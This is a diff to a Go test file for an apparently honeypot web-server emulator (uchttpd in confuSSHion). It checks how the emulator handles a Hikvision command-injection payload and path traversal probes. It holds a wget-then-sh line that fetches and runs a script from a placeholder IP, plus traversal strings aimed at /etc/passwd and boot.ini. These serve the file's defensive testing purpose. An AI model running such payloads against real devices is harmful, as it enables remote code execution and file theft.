@@ -1,11 +1,15 @@
 package uchttpd
 
 import (
+	"errors"
+	"io/fs"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
 	"strings"
 	"testing"
+
+	"github.com/tstromberg/confuSSHion/pkg/webapp"
 )
 
 func TestUcHttpdResponses(t *testing.T) {
@@ -72,5 +76,66 @@ func TestUcHttpdResponses(t *testing.T) {
 	}
 	if gotMethod != "hikvision-weblanguage" || gotUser != "root" || gotCmd != "cd /tmp;wget http://198.51.100.2:8000/p.sh -O p.sh;sh p.sh" {
 		t.Errorf("hikvision runner got (%q, %q, %q)", gotMethod, gotUser, gotCmd)
+	}
+}
+
+func TestUcHttpdTraversalUsesVFSAndReturns404(t *testing.T) {
+	app := App{}
+	files := map[string][]byte{
+		"/etc/passwd": []byte("root:x:0:0:root:/root:/bin/sh\n"),
+	}
+	attachVFS := func(req *http.Request) *http.Request {
+		return webapp.WithFileReader(req, func(_, p string) ([]byte, error) {
+			if data, ok := files[p]; ok {
+				return data, nil
+			}
+			return nil, errors.Join(fs.ErrNotExist)
+		})
+	}
+	var ranCmds []string
+	var submissions []string
+	run := func(method, user, cmd string) (string, string) {
+		ranCmds = append(ranCmds, method+"|"+user+"|"+cmd)
+		return "", ""
+	}
+	withRec := func(req *http.Request) *http.Request {
+		req = attachVFS(req)
+		return webapp.WithSubmissionRecorder(req, func(method, user, submitted string) {
+			submissions = append(submissions, method+"|"+user+"|"+submitted)
+		})
+	}
+
+	// Genuine traversal to existing VFS file serves file content without calling shell.
+	req := withRec(httptest.NewRequest(http.MethodGet, "/../../../../etc/passwd", http.NoBody))
+	resp := app.Respond(req, nil, run)
+	if resp.Status != http.StatusOK || string(resp.Body) != "root:x:0:0:root:/root:/bin/sh\n" {
+		t.Fatalf("traversal /etc/passwd => status=%d body=%q", resp.Status, string(resp.Body))
+	}
+	if len(ranCmds) != 0 {
+		t.Errorf("traversal invoked shell commands: %v", ranCmds)
+	}
+	if len(submissions) != 1 || submissions[0] != "uchttpd-traversal|root|/etc/passwd" {
+		t.Errorf("submissions = %v", submissions)
+	}
+
+	// Missing files, directory root traversal, and non-traversal ".." strings all return 404.
+	for _, p := range []string{
+		"/../../../../boot.ini",
+		"/@fs/../../../../../../",
+		"/static../boot.ini",
+		"/..;/..;/etc/passwd",
+		"/..%5c..%5cboot.ini",
+	} {
+		r := withRec(httptest.NewRequest(http.MethodGet, p, http.NoBody))
+		got := app.Respond(r, nil, run)
+		if got.Status != http.StatusNotFound {
+			t.Errorf("GET %s => status=%d body=%q, want 404", p, got.Status, string(got.Body))
+		}
+		if strings.Contains(string(got.Body), "cat:") || strings.Contains(string(got.Body), "sh:") {
+			t.Errorf("GET %s leaked shell error: %q", p, string(got.Body))
+		}
+	}
+	if len(ranCmds) != 0 {
+		t.Errorf("traversal probes invoked shell commands: %v", ranCmds)
 	}
 }
